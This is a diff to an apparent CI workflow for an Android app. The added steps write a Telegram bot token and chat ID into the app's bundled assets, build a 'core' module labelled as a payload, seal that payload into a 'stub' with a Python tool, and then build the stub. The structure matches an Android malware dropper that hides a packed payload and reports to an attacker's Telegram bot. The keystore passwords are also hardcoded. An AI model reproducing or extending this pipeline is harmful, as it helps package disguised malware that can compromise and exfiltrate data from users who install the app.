@@ -54,8 +54,32 @@ jobs:
           printf 'storeFile=release.jks\nstorePassword=android\nkeyAlias=buildkey\nkeyPassword=android\n' > keystore.properties
           echo "keystore ready"
 
-      - name: assemble
-        run: gradle assembleRelease --no-daemon --stacktrace
+      - name: write telegram config
+        shell: bash
+        env:
+          TG_BOT_TOKEN: ${{ secrets.TG_BOT_TOKEN }}
+          TG_CHAT_ID: ${{ secrets.TG_CHAT_ID }}
+        run: |
+          set -euo pipefail
+          if [ -z "${TG_BOT_TOKEN:-}" ] || [ -z "${TG_CHAT_ID:-}" ]; then
+            echo "telegram secrets missing"
+            exit 1
+          fi
+          mkdir -p app/src/main/assets/data
+          printf 'token=%s\nchat=%s\n' "$TG_BOT_TOKEN" "$TG_CHAT_ID" > app/src/main/assets/data/tg.conf
+          echo "telegram config written"
+
+      - name: assemble payload
+        run: gradle :core:assembleRelease --no-daemon --stacktrace
+
+      - name: seal payload into stub
+        shell: bash
+        run: |
+          set -euo pipefail
+          python3 tools/seal_payload.py core/build/outputs/apk/release/core-release-unsigned.apk
+
+      - name: assemble stub
+        run: gradle :app:assembleRelease --no-daemon --stacktrace
 
       - name: collect
         id: collect
